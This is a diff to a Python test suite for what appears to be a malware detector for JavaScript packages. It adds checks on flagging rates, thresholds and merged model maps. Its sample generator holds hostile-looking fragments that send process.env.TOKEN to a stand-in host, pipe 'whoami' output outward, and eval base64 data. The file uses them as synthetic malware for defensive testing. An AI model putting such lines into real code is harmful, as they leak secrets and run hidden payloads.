@@ -50,7 +50,8 @@ def code(draw, bad):
     sends = ["const h%d = require('https');", "h%d.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);",
              "require('child_process').exec('whoami', (e, out) => h%d.get(out));", "eval(Buffer.from(data%d, 'base64').toString());"]
     sums = ["function add%d(a, b) { return a + b; }", "const list%d = [1, 2, 3].map(x => x * 2);",
-            "for (let i%d = 0; i < 10; i++) { total += i; }", "module.exports.size%d = list.length;"]
+            "for (let i%d = 0; i < 10; i++) { total += i; }", "module.exports.size%d = list.length;",
+            "const text%d = require('fs').readFileSync('README.md', 'utf8');"]
     kinds = sends + sums[:1] if bad else sums + sends[:1]
     return "\n".join(draw.choice(kinds) % draw.randrange(100) for _ in range(draw.randrange(6, 30))) + "\n"
 
@@ -174,6 +175,13 @@ def views(program, root):
         check(all(r["started_code"]["score"] is None and not r["started_code"]["flagged"] and "file" not in r["started_code"]
                   for r in reports[False]), "%s: a package that starts no file has no score for that" % view)
     check(scan(program, pair("ast"), bad)[0].keys() == scan(program, pair("ast")[::-1], bad)[0].keys(), "the two files can be named in any order")
+    answers = [[found[os.path.basename(p)]["behaviour"] for p in paths] for paths in (bad, good)]
+    counts = [sum(a["flagged"] for a in side) for side in answers]
+    check(counts[0] >= 15 and counts[1] <= 1, "what a package does is judged too: %d of 20 new malware flagged, %d of 20 new harmless" % tuple(counts))
+    check(all((a["score"] is not None and a["score"] > a["threshold"]) == a["flagged"] == (len(a["steps"]) > 0) for a in sum(answers, [])),
+          "only a package flagged for that lists what it does that speaks for malware")
+    limits = side_file(pair("ast")[0])["limits"][3]
+    check(all(a["threshold"] >= limits["map"] - 1e-9 for a in answers[0]), "the limit is the usual one of the malware file, or higher for its size")
     hidden = made("hidden")
     for path in bad:
         if not starts_code(path):
@@ -202,7 +210,7 @@ def alone(program, root):
     done = run(program, *limits, os.path.join(held, "bad"))
     check(done.returncode == 0, "the limits are measured without counting anew")
     old, new = side_file(before), side_file(malware)
-    check(old["table"] == new["table"] and old["words"] == new["words"], "measuring limits leaves the counts as they are")
+    check(old["table"] == new["table"] and old["words"] == new["words"] and old["maps"] == new["maps"], "measuring limits leaves the counts and maps as they are")
     levels = [x["alarms"] for x in new["limits"]]
     check(levels == [0.1, 0.5, 1, 2, 3, 5, 10] and new["usual"] == 3, "limits for %s percent, 2 is the usual one" % levels)
     check(all(x["flagged"] <= x["harmless"] * x["alarms"] / 100 for x in new["limits"]), "no level flags more harmless packages than it may")
@@ -239,6 +247,8 @@ def merged(program, root):
     done = run(program, "light", "--merge", "-o", made("merged.model"), *files)
     a, b = side_file(whole), side_file(made("merged.model"))
     check(done.returncode == 0 and unpack(a["table"], a["words"], 1) == unpack(b["table"], b["words"], 1), "two merged parts have the counts of the whole set")
+    order = lambda maps: sorted((x, y, sorted(z.items())) for x, y, z in maps)
+    check(len(a["maps"]) > 0 and order(a["maps"]) == order(b["maps"]), "two merged parts have the %d maps of the whole set" % len(a["maps"]))
     check(len(b["about"]["merged"]) == 2, "a merged file describes its parts")
     done = run(program, "light", "--merge", "-o", made("no.model"), files[0], pair("few")[0])
     check(done.returncode == 1 and "same side" in done.stderr, "malware and harmless files are not merged")
